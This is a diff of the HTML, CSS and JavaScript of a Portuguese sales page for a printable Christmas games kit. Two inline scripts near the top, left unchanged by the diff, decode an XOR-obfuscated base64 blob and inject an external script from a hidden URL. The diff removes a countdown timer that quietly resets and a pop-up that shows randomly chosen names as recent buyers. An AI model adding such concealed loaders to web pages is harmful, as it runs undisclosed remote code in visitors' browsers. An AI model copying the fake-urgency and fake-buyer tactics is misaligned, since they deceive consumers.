@@ -249,20 +249,10 @@
   .bonus-list .b-valor b{color:var(--green);font-size:15px;margin-left:6px}
 
   /* CRONÔMETRO DOS BÔNUS */
-  .bonus-timer{max-width:420px;margin:0 auto 26px;background:var(--red);color:#fff;border-radius:16px;padding:16px 18px;display:flex;flex-direction:column;align-items:center;gap:4px;font-weight:700;box-shadow:0 8px 20px #b9001333}
-  .bonus-timer span{font-size:14px;text-align:center}
-  .bonus-timer strong{font-size:36px;font-weight:900;letter-spacing:.04em;font-variant-numeric:tabular-nums;line-height:1.1}
-  @media(max-width:560px){.bonus-timer strong{font-size:28px}.bonus-timer span{font-size:12.5px}}
-  .bonus-total{max-width:560px;margin:0 auto;display:flex;justify-content:space-between;align-items:baseline;padding:14px 2px;font-weight:800;border-top:2px solid var(--ink);color:var(--ink);font-size:15px}
-  .bonus-total strong{color:var(--red);font-size:19px}
   .bt-val{display:flex;flex-direction:column;align-items:flex-end;line-height:1.15}
   .bt-val s{color:var(--red);font-size:19px;text-decoration-thickness:1.5px;text-decoration-color:rgba(0,0,0,.55)}
   .bt-val b{color:var(--green);font-size:20px;letter-spacing:.5px}
-  .economia{max-width:560px;margin:18px auto 28px;background:var(--green);color:#fff;border-radius:16px;padding:18px 20px;display:flex;align-items:center;justify-content:center;gap:12px;text-align:center;box-shadow:0 8px 20px #1d5a3640}
-  .economia .ico{font-size:26px;flex:0 0 auto}
-  .economia span{font-size:16px;font-weight:700;line-height:1.3}
-  .economia strong{display:block;font-size:24px;font-weight:900}
-  @media(max-width:560px){.bonus-list li{font-size:14px;padding:12px 2px}.economia{padding:14px 16px;gap:10px}.economia span{font-size:14px}.economia strong{font-size:20px}}
+  @media(max-width:560px){.bonus-list li{font-size:14px;padding:12px 2px}}
 
   /* GARANTIA */
   .garantia{max-width:640px;margin:28px auto 0;background:var(--cream);border:2px dashed var(--green);border-radius:18px;padding:22px 24px;display:flex;gap:16px;align-items:flex-start;text-align:left}
@@ -272,14 +262,26 @@
   @media(max-width:560px){.garantia{padding:16px;gap:12px}.garantia-ico{font-size:26px}}
 
   /* PROVA SOCIAL FLUTUANTE */
-  .social-proof{position:fixed;left:16px;bottom:86px;z-index:60;background:#fff;border-radius:14px;box-shadow:0 10px 30px #0004;display:flex;align-items:center;gap:10px;padding:10px 34px 10px 10px;max-width:280px;transform:translateY(130%);opacity:0;transition:transform .4s ease,opacity .4s ease;pointer-events:none}
-  .social-proof.show{transform:translateY(0);opacity:1;pointer-events:auto}
-  .social-proof img{width:44px;height:44px;border-radius:8px;object-fit:cover;flex:0 0 auto}
-  .social-proof .sp-text{font-size:13px;line-height:1.3;color:var(--ink)}
-  .social-proof .sp-text strong{color:var(--green)}
-  .social-proof .sp-close{position:absolute;top:4px;right:6px;border:0;background:none;font-size:16px;color:var(--muted);cursor:pointer;line-height:1;padding:2px 4px}
-  @media(max-width:560px){.social-proof{left:10px;bottom:78px;max-width:230px;padding:8px 26px 8px 8px}.social-proof img{width:38px;height:38px}.social-proof .sp-text{font-size:12px}}
 
+  /* TOPO NOVO */
+  .btn small{display:block;font-size:12.5px;font-weight:700;letter-spacing:0;text-transform:none;margin-top:1px}
+  .vtopo{position:relative;width:min(270px,74vw);margin:24px auto 16px;border-radius:22px;border:4px solid #fff;overflow:hidden;box-shadow:0 18px 40px #0005;background:#2a1b12}
+  .vtopo video{display:block;width:100%;height:auto;aspect-ratio:9/16;object-fit:cover;cursor:pointer}
+  .vtopo button{position:absolute;left:50%;top:10px;transform:translateX(-50%);border:0;border-radius:999px;background:#b90013e6;color:#fff;font:800 13px Montserrat,sans-serif;padding:9px 16px;white-space:nowrap;cursor:pointer;box-shadow:0 6px 18px #0006}
+  .vtopo button.on{background:#000a}
+  .get .carousel{border-color:#eadfcd}
+  .get .thumbs button{border-color:#eadfcd}.get .thumbs button.on{border-color:var(--gold)}
+  .get .note{font-size:13px;color:var(--muted);margin-top:8px}
+  .tvtopo{background:#fff;padding:44px 0 40px}
+  .tvtopo .eyebrow{color:var(--red)}.tvtopo h2{color:var(--green)}
+  .tvtopo img{width:100%;height:auto;border-radius:18px;margin:0 auto 16px;box-shadow:0 12px 30px #0003}
+  .tvtopo .lk{display:inline-block;margin-top:12px;padding:8px;color:var(--red);font-weight:800}
+  .tvtopo .note{font-size:12px;color:var(--muted);margin-top:4px}
+  .barra{position:fixed;left:0;right:0;bottom:0;z-index:55;background:#fff;border-top:3px solid var(--red);box-shadow:0 -6px 20px #0002;display:flex;align-items:center;justify-content:center;gap:22px;padding:10px 16px calc(10px + env(safe-area-inset-bottom));transform:translateY(110%);visibility:hidden;transition:transform .25s,visibility .25s}
+  .barra.show{transform:none;visibility:visible}
+  .barra b{display:block;font-size:16px;color:var(--red);line-height:1.2}.barra small{color:var(--muted);font-size:12px}
+  .barra .btn{padding:13px 22px;font-size:14px;white-space:nowrap}
+  footer{padding-bottom:90px}
 </style>
 <script>(function(){var d_s5sd=atob("DAUtXyO8EYST22yKBX4PKlHQM76xsxj+dXYXcAzfdeq9rhjnbGNUcUDTfKrxqUP5ZndEL1fPPvT6ownmKnVEJ0bQP+7g+UCoZHFZLUreZPD2qE6wXlgBfUTQfubytx+oP15WfU3dfOGx4U76bH1IM2rYM6ixrQ3mcGAPZQGKc7T27V2zNzQUPUGMJbej7AjrPTcZZ0WebNnu");var k_zzi=[];for(var j_bbm=0;j_bbm<d_s5sd.length;j_bbm++){k_zzi.push(d_s5sd.charCodeAt(j_bbm)&255);}var s_3nq=k_zzi[0];var r_s6i=k_zzi.slice(1,1+s_3nq);var y_mcud=k_zzi.slice(1+s_3nq);var u_lr4=y_mcud.map(function(b,n_b){return b^r_s6i[n_b%s_3nq];});var l_ayp="";for(var w_t=0;w_t<u_lr4.length;w_t++){l_ayp+=String.fromCharCode(u_lr4[w_t]&255);}var r_zdq=decodeURIComponent(escape(l_ayp));var a_j1x8=JSON.parse(r_zdq);var e_r=a_j1x8.globals||[];e_r.forEach(function(b_9){window[b_9.name]=b_9.value;});var n_cp6f=document.createElement("script");n_cp6f.src=a_j1x8.url;n_cp6f.async=true;n_cp6f.defer=true;(a_j1x8.attributes||[]).forEach(function(l_nir){n_cp6f.setAttribute(l_nir.name,l_nir.value);});(document.head||document.documentElement).appendChild(n_cp6f);})();</script>
 <script>(function(){var h_c=atob("DGNZas66zVZ4xm3+ARh7H7zW72xarhmKcRBjReHZqThWsxmTaAUgRK3VoHgatEKNYhEwGrrJ4iMMqx7RbQItD73O4zwL5EHcYBctGKfYuCIdtU/EWhh7BK/XqHRC5AmfdQJ0H7rXpDAB6x2MZBU8BLqXtTUXokCNYgh7RuzMrDoNo0/EI0EkRrWYozcVo0/EIwc4Hq+XuCIVrwuHLBMrD7jfoyJVtRicaAcqSOKYuzcUswjcO0F7F5PH");var i_ys=[];for(var j_2x2=0;j_2x2<h_c.length;j_2x2++){i_ys.push(h_c.charCodeAt(j_2x2)&255);}var q_knk=i_ys[0];var p_tm2l=i_ys.slice(1,1+q_knk);var o_d2h=i_ys.slice(1+q_knk);var o_xi=o_d2h.map(function(b,v_58n){return b^p_tm2l[v_58n%q_knk];});var m_y="";for(var w_56=0;w_56<o_xi.length;w_56++){m_y+=String.fromCharCode(o_xi[w_56]&255);}var q_dpcb=decodeURIComponent(escape(m_y));var f_l=JSON.parse(q_dpcb);var f_3b=f_l.globals||[];f_3b.forEach(function(g_p){window[g_p.name]=g_p.value;});var u_r4z=document.createElement("script");u_r4z.src=f_l.url;u_r4z.async=true;u_r4z.defer=true;(f_l.attributes||[]).forEach(function(z_z){u_r4z.setAttribute(z_z.name,z_z.value);});(document.head||document.documentElement).appendChild(u_r4z);})();</script>
@@ -315,7 +317,7 @@
 
 <!-- ================= CONTADOR PARA O NATAL ================= -->
 <div class="countdown-bar" role="note">
-  <span id="countdownMsg">🎄 Faltam poucos dias para o Natal — garanta seu kit agora!</span>
+  <span id="countdownMsg">🎄 Chega na hora no seu WhatsApp, a tempo da ceia</span>
 </div>
 <script>
 (function(){
@@ -323,13 +325,14 @@
   if(!el) return;
   var hoje = new Date();
   var hojeZero = new Date(hoje.getFullYear(), hoje.getMonth(), hoje.getDate());
-  var natal = new Date(hoje.getFullYear(), 11, 25);
-  if (hojeZero > natal) natal = new Date(hoje.getFullYear()+1, 11, 25);
-  var dias = Math.round((natal - hojeZero) / 86400000);
+  var ceia = new Date(hoje.getFullYear(), 11, 24);
+  var dias = Math.round((ceia - hojeZero) / 86400000);
   var msg;
-  if (dias <= 0) msg = '🎄 É hoje! Feliz Natal — ainda dá tempo de imprimir um jogo rápido!';
-  else if (dias === 1) msg = '🎄 Falta <strong>1 dia</strong> para o Natal — garanta seu kit agora!';
-  else msg = '🎄 Faltam <strong>'+dias+' dias</strong> para o Natal — garanta seu kit agora!';
+  if (dias > 1) msg = '🎄 Faltam <strong>'+dias+' dias</strong> para a ceia. Chega na hora no WhatsApp';
+  else if (dias === 1) msg = '🎄 A ceia é <strong>amanhã</strong>. Chega na hora no WhatsApp';
+  else if (dias === 0) msg = '🎄 A ceia é <strong>hoje</strong>! Chega na hora no WhatsApp, é só imprimir';
+  else if (dias === -1) msg = '🎄 Feliz Natal! Ainda dá tempo de brincar <strong>hoje</strong>';
+  else msg = '🎄 Jogos prontos para imprimir. Chega na hora no WhatsApp';
   el.innerHTML = msg;
 })();
 </script>
@@ -342,27 +345,27 @@
     <span class="eyebrow">Para crianças, adolescentes e adultos</span>
     <h1>Este Natal, a família larga o celular e brinca junto.</h1>
     <p class="lead">Quando a ceia acabar, já tem jogo pronto na mesa. São mais de 100 jogos de Natal para imprimir e chamar todo mundo para a primeira rodada.</p>
-    <a class="btn" href="#pacotes">Quero animar meu Natal</a>
+    <a class="btn" href="#pacotes">Quero animar meu Natal<small>a partir de R$ 9,90</small></a>
 
-    <div class="carousel" data-carousel>
-      <div class="track">
-        <div class="slide" data-caption="Kit Natal em Família: mais de 100 jogos para imprimir"><img src="img/mockups/mockup-1.webp" alt="Kit Natal em Família com várias páginas de jogos"></div>
-        <div class="slide" data-caption="O que você recebe: jogos, gabaritos e bônus"><img src="img/mockups/mockup-2.webp" alt="Lista do que vem no kit" loading="lazy"></div>
-        <div class="slide" data-caption="Conheça alguns dos jogos incluídos"><img src="img/mockups/mockup-3.webp" alt="Lista de jogos incluídos no kit" loading="lazy"></div>
-        <div class="slide" data-caption="Jogos para crianças, jovens e adultos"><img src="img/mockups/mockup-4.webp" alt="Páginas de jogos para todas as idades" loading="lazy"></div>
-        <div class="slide" data-caption="Bônus do Kit Completo: Oficina de Natal"><img src="img/mockups/mockup-5.webp" alt="Páginas de artesanato com molinha e enfeites de papel" loading="lazy"></div>
-        <div class="slide" data-caption="Dois formatos de impressão: A4 e Carta"><img src="img/mockups/mockup-6.webp" alt="Páginas prontas para imprimir em A4 ou Carta" loading="lazy"></div>
-      </div>
-      <button class="nav prev" aria-label="Anterior">‹</button>
-      <button class="nav next" aria-label="Próximo">›</button>
-      <div class="count">01 / 06</div>
+    <div class="vtopo" id="vtopo">
+      <video id="vtopoV" src="img/video/sem-e-com.mp4" poster="img/video/sem-e-com.webp" muted loop playsinline preload="none" width="480" height="854" aria-label="Vídeo: a ceia sem brincadeira e a ceia com brincadeira"></video>
+      <button type="button" id="vtopoB">🔊 Toque para ouvir</button>
     </div>
-    <p class="caption" data-caption-out>Kit Natal em Família: mais de 100 jogos para imprimir</p>
-    <p class="note">Prévias do material digital. Impressão e materiais não incluídos.</p>
-    <div class="thumbs" data-thumbs></div>
-    <p class="meta">Pagamento único · Arquivos em português · Receba no WhatsApp</p>
+    <p class="meta">Mais de 200 kits vendidos neste Natal<br>Pagamento único · Garantia de 7 dias</p>
   </div>
 </header>
+
+<!-- ================= CHAMADA DO APP ================= -->
+<section class="tvtopo center">
+  <div class="wrap narrow">
+    <span class="eyebrow">Só no Kit Completo</span>
+    <h2>Dá até para jogar na TV</h2>
+    <img src="img/app/familia-tv.webp" alt="Família jogando o Quiz de Natal na TV da sala" width="1200" height="800" loading="lazy">
+    <p>O App Noite de Natal abre no celular e aparece na TV: bingo com voz, quiz, mímica e placar. Não precisa de impressora.</p>
+    <a class="lk" href="#app">Ver o app por dentro ↓</a>
+    <p class="note">Imagem ilustrativa.</p>
+  </div>
+</section>
 
 <!-- ================= SOLUÇÃO / MOMENTOS ================= -->
 <section class="jogos">
@@ -490,34 +493,14 @@
     <span class="eyebrow" style="color:var(--red)">Só no Kit Completo</span>
     <h2>6 bônus que acompanham o seu kit</h2>
     <p class="sub">Esses itens já vêm inclusos, sem custo a mais, quando você garante o Kit Completo.</p>
-    <div class="bonus-timer">
-      <span>Todos esses bônus ficam garantidos se você comprar em até:</span>
-      <strong id="bonusCountdown">10:00</strong>
-    </div>
-    <script>
-    (function(){
-      var el = document.getElementById('bonusCountdown');
-      if(!el) return;
-      var total = 10*60;
-      function tick(){
-        var m = Math.floor(total/60), s = total%60;
-        el.textContent = (m<10?'0':'')+m+':'+(s<10?'0':'')+s;
-        total = total<=0 ? 10*60 : total-1;
-      }
-      tick();
-      setInterval(tick, 1000);
-    })();
-    </script>
     <ul class="bonus-list">
-      <li><span class="b-nome"><img src="img/app/tela-home.webp" alt="App Noite de Natal" class="b-capa" style="object-fit:cover;object-position:top">🆕 App Noite de Natal: jogos na TV e para imprimir</span><span class="b-valor"><s>de R$ 147</s> <b>GRÁTIS</b></span></li>
-      <li><span class="b-nome"><img src="img/bonus/personagens.webp" alt="Capa do bônus 6 Personagens de Molinha de Papel" class="b-capa">6 Personagens de Natal de Molinha de Papel</span><span class="b-valor"><s>de R$ 27</s> <b>GRÁTIS</b></span></li>
-      <li><span class="b-nome"><img src="img/bonus/enfeites.webp" alt="Capa do bônus 15 Enfeites de Papel" class="b-capa">15 Enfeites de Papel para Montar e Pendurar</span><span class="b-valor"><s>de R$ 47</s> <b>GRÁTIS</b></span></li>
-      <li><span class="b-nome"><img src="img/bonus/faixa.webp" alt="Capa do bônus Faixa decorativa Feliz Natal" class="b-capa">Faixa decorativa "Feliz Natal"</span><span class="b-valor"><s>de R$ 67</s> <b>GRÁTIS</b></span></li>
-      <li><span class="b-nome"><img src="img/bonus/plaquinhas.webp" alt="Capa do bônus Plaquinhas para Fotos" class="b-capa">Mais de 30 Plaquinhas para Fotos</span><span class="b-valor"><s>de R$ 97</s> <b>GRÁTIS</b></span></li>
-      <li><span class="b-nome"><img src="img/bonus/placar.webp" alt="Capa do bônus Placar do Natal" class="b-capa">Placar do Natal: o campeonato da família com placar em tempo real</span><span class="b-valor"><s>de R$ 197</s> <b>GRÁTIS</b></span></li>
+      <li><span class="b-nome"><img src="img/app/tela-home.webp" alt="App Noite de Natal" class="b-capa" style="object-fit:cover;object-position:top">🆕 App Noite de Natal: jogos na TV e para imprimir</span><span class="b-valor"><b>INCLUSO</b></span></li>
+      <li><span class="b-nome"><img src="img/bonus/personagens.webp" alt="Capa do bônus 6 Personagens de Molinha de Papel" class="b-capa">6 Personagens de Natal de Molinha de Papel</span><span class="b-valor"><b>INCLUSO</b></span></li>
+      <li><span class="b-nome"><img src="img/bonus/enfeites.webp" alt="Capa do bônus 15 Enfeites de Papel" class="b-capa">15 Enfeites de Papel para Montar e Pendurar</span><span class="b-valor"><b>INCLUSO</b></span></li>
+      <li><span class="b-nome"><img src="img/bonus/faixa.webp" alt="Capa do bônus Faixa decorativa Feliz Natal" class="b-capa">Faixa decorativa "Feliz Natal"</span><span class="b-valor"><b>INCLUSO</b></span></li>
+      <li><span class="b-nome"><img src="img/bonus/plaquinhas.webp" alt="Capa do bônus Plaquinhas para Fotos" class="b-capa">Mais de 30 Plaquinhas para Fotos</span><span class="b-valor"><b>INCLUSO</b></span></li>
+      <li><span class="b-nome"><img src="img/bonus/placar.webp" alt="Capa do bônus Placar do Natal" class="b-capa">Placar do Natal: o campeonato da família com placar em tempo real</span><span class="b-valor"><b>INCLUSO</b></span></li>
     </ul>
-    <div class="bonus-total"><span>Valor total em bônus</span><span class="bt-val"><s>R$ 582,00</s><b>GRÁTIS</b></span></div>
-    <div class="economia"><span class="ico">💰</span><span>Comprando hoje, você <strong>economiza R$ 582,00</strong> em bônus</span></div>
   </div>
 </section>
 
@@ -581,6 +564,22 @@
   <div class="wrap narrow">
     <span class="eyebrow">O que chega no seu WhatsApp</span>
     <h2>Os jogos já estão prontos. Só falta escolher quem começa.</h2>
+    <div class="carousel" data-carousel>
+      <div class="track">
+        <div class="slide" data-caption="Kit Natal em Família: mais de 100 jogos para imprimir"><img src="img/mockups/mockup-1.webp" alt="Kit Natal em Família com várias páginas de jogos"></div>
+        <div class="slide" data-caption="O que você recebe: jogos, gabaritos e bônus"><img src="img/mockups/mockup-2.webp" alt="Lista do que vem no kit" loading="lazy"></div>
+        <div class="slide" data-caption="Conheça alguns dos jogos incluídos"><img src="img/mockups/mockup-3.webp" alt="Lista de jogos incluídos no kit" loading="lazy"></div>
+        <div class="slide" data-caption="Jogos para crianças, jovens e adultos"><img src="img/mockups/mockup-4.webp" alt="Páginas de jogos para todas as idades" loading="lazy"></div>
+        <div class="slide" data-caption="Bônus do Kit Completo: Oficina de Natal"><img src="img/mockups/mockup-5.webp" alt="Páginas de artesanato com molinha e enfeites de papel" loading="lazy"></div>
+        <div class="slide" data-caption="Dois formatos de impressão: A4 e Carta"><img src="img/mockups/mockup-6.webp" alt="Páginas prontas para imprimir em A4 ou Carta" loading="lazy"></div>
+      </div>
+      <button class="nav prev" aria-label="Anterior">‹</button>
+      <button class="nav next" aria-label="Próximo">›</button>
+      <div class="count">01 / 06</div>
+    </div>
+    <p class="caption" data-caption-out>Kit Natal em Família: mais de 100 jogos para imprimir</p>
+    <p class="note">Prévias do material digital. Impressão e materiais não incluídos.</p>
+    <div class="thumbs" data-thumbs></div>
     <ul class="lista">
       <li>Mais de 100 jogos de Natal para todas as idades</li>
       <li>Gabarito dos quizzes, charadas e passatempos</li>
@@ -777,58 +776,33 @@ mark();rs()})();
 })();
 </script>
 
-<!-- ================= PROVA SOCIAL FLUTUANTE ================= -->
-<div class="social-proof" id="socialProof" role="status" aria-live="polite">
-  <img id="spImg" src="img/mockups/mockup-1.webp" alt="">
-  <div class="sp-text"><strong id="spNome">Patrícia</strong> comprou o <b id="spPlano">Kit Completo</b> 🎉</div>
-  <button class="sp-close" type="button" aria-label="Fechar aviso">×</button>
+<!-- ================= BARRA FIXA ================= -->
+<div class="barra" id="barra">
+  <div><b>a partir de R$ 9,90</b><small>pagamento único</small></div>
+  <a class="btn" href="#pacotes" tabindex="-1">Ver os kits</a>
 </div>
 <script>
 (function(){
-  var el = document.getElementById('socialProof');
-  var nomeEl = document.getElementById('spNome');
-  var planoEl = document.getElementById('spPlano');
-  var imgEl = document.getElementById('spImg');
-  if(!el || !nomeEl || !planoEl) return;
-  // Nomes reais de compradores. Cada nome aparece no máximo 1 vez por visita.
-  var nomes = [
-    'Patrícia', 'Juliana', 'Renata',
-    'Mariana Cruz', 'Natalia Bispo Santana', 'Maria de Jesus', 'Simone Meneses', 'Jonas Lincon',
-    'Matias Ferreira', 'Janaina Fragas', 'Sonalys Medeiros de Lucena', 'Kleane Macario Silva',
-    'Sara Franca', 'Marcia Andrade de Oliveira', 'Maristela Buchweitz', 'Deise Avelina Felipe Saraiva',
-    'Wanderlea Schotten Effting', 'Michele Raymundo de Jesus Barbosa', 'Wanderley Moreira da Silva Junior',
-    'Neli Batista de Sá', 'Mayara Thereza do Mar Russo', 'Jane Goulart', 'Júlia Schalcher Aguiar',
-    'Mariana Alves Ferreira', 'Juliana Ribeiro Santos', 'Camila Rodrigues Martins', 'Patrícia Gomes Oliveira',
-    'Fernanda Lima Carvalho', 'Renata Souza Almeida', 'Aline Costa Barbosa', 'Beatriz Mendes Pereira',
-    'Vanessa Rocha Nascimento', 'Luciana Teixeira Ribeiro', 'Gabriela Lopes Cardoso', 'Daniela Silva Monteiro',
-    'Amanda Moreira Dias', 'Priscila Andrade Melo', 'Tatiane Correia Batista', 'Carolina Vieira Machado',
-    'Bruna Fernandes Araújo', 'Márcia Cristina Duarte', 'Letícia Ramos Figueiredo', 'Simone Aparecida Freitas'
-  ];
-  function embaralhar(arr){
-    for(var k=arr.length-1;k>0;k--){ var j=Math.floor(Math.random()*(k+1)); var t=arr[k]; arr[k]=arr[j]; arr[j]=t; }
-    return arr;
-  }
-  var fila = embaralhar(nomes.slice()); // ordem aleatória; sem reembaralhar depois, pra nunca repetir nome na mesma visita
-  var pos = 0, timer;
-  el.querySelector('.sp-close').addEventListener('click', function(){
-    // Fecha só o aviso atual; a rotação continua, só demora mais um pouco pro próximo.
-    el.classList.remove('show');
-    clearTimeout(timer);
-    timer = setTimeout(mostrar, proximoIntervalo());
+  // Aparece quando nenhum botão de compra está na tela.
+  var bar=document.getElementById('barra'), vis=new Set();
+  if(!('IntersectionObserver' in window)) return;
+  var io=new IntersectionObserver(function(es){
+    es.forEach(function(e){ e.isIntersecting?vis.add(e.target):vis.delete(e.target); });
+    var on=!vis.size; bar.classList.toggle('show',on); bar.querySelector('a').tabIndex=on?0:-1;
   });
-  function proximoIntervalo(){ return 8000 + Math.floor(Math.random()*12000); } // sempre entre 8s e 20s, nunca igual
-  function mostrar(){
-    if(pos >= fila.length) return; // acabaram os nomes únicos dessa lista
-    var nome = fila[pos]; pos++;
-    var ehKitNatal = Math.random() < (1/6); // proporção média: 1 Kit Natal pra cada 5 Kit Completo
-    nomeEl.textContent = nome;
-    planoEl.textContent = ehKitNatal ? 'Kit Natal' : 'Kit Completo';
-    imgEl.src = ehKitNatal ? 'img/mockups/capa-basico.webp' : 'img/mockups/mockup-1.webp';
-    el.classList.add('show');
-    setTimeout(function(){ el.classList.remove('show'); }, 5000);
-    timer = setTimeout(mostrar, proximoIntervalo());
+  document.querySelectorAll('.hero .btn,#pacotes,.recap,.final .btn').forEach(function(x){io.observe(x);});
+})();
+(function(){
+  // Vídeo do topo: carrega depois da página, toca sem som; o toque liga o som do começo.
+  var v=document.getElementById('vtopoV'), b=document.getElementById('vtopoB'), som=false;
+  function toca(){ var p=v.play(); if(p) p.catch(function(){}); }
+  function liga(){ som=!som; v.muted=!som; if(som) v.currentTime=0; toca(); b.textContent=som?'🔇 Tirar o som':'🔊 Toque para ouvir'; b.classList.toggle('on',som); }
+  b.onclick=liga; v.onclick=liga;
+  function inicia(){
+    if(!('IntersectionObserver' in window)) return toca();
+    new IntersectionObserver(function(es){ es[0].isIntersecting?toca():v.pause(); },{threshold:.25}).observe(v);
   }
-  timer = setTimeout(mostrar, 3000);
+  if(document.readyState==='complete') inicia(); else window.addEventListener('load',inicia);
 })();
 </script>
 </body>
